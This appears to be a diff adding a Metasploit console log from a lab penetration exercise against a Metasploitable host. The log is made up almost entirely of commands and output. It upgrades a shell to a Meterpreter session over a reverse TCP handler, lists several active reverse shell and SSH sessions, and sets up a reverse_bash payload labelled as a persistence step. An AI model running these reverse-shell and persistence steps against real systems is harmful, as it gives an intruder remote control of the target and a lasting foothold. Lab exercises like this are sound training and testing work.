@@ -1,0 +1,35 @@
+resource (/tmp/p4.rc)> echo === 4.5 C2: upgrade the root session to meterpreter ===
+[*] exec: echo === 4.5 C2: upgrade the root session to meterpreter ===
+
+=== 4.5 C2: upgrade the root session to meterpreter ===
+resource (/tmp/p4.rc)> sessions -u 2
+[*] Executing 'post/multi/manage/shell_to_meterpreter' on session: [2]
+[*] Upgrading session ID: 2
+[*] Starting exploit/multi/handler
+[*] Started reverse TCP handler on 192.168.175.131:4444 
+[*] Sending stage (1079144 bytes) to 192.168.175.135
+[*] Meterpreter session 3 opened (192.168.175.131:4444 -> 192.168.175.135:59381) at 2026-12-26 06:43:07 -0500
+[*] Command stager progress: 100.00% (773/773 bytes)
+resource (/tmp/p4.rc)> sleep 50
+resource (/tmp/p4.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type                   Information                            Connection
+  --  ----  ----                   -----------                            ----------
+  1         shell cmd/unix                                                192.168.175.131:4444 -> 192.168.175.135:39467 (192.168.175.135)
+  2         shell linux            SSH msfadmin @ 192.168.175.135:22      192.168.175.131:43569 -> 192.168.175.135:22 (192.168.175.135)
+  3         meterpreter x86/linux  msfadmin @ metasploitable.localdomain  192.168.175.131:4444 -> 192.168.175.135:59381 (192.168.175.135)
+
+resource (/tmp/p4.rc)> sessions -i 3 -c "getuid; sysinfo" 2>/dev/null || sessions -i 4 -c "getuid; sysinfo"
+[-] Invalid session identifier: 4
+[-] Invalid session identifier: 4
+resource (/tmp/p4.rc)> echo === 4.5 persistence: the listener first ===
+[*] exec: echo === 4.5 persistence: the listener first ===
+
+=== 4.5 persistence: the listener first ===
+resource (/tmp/p4.rc)> use exploit/multi/handler
+[*] Using configured payload generic/shell_reverse_tcp
+resource (/tmp/p4.rc)> set PAYLOAD cmd/unix/reverse_bash
+PAYLOAD => cmd/unix/reverse_bash
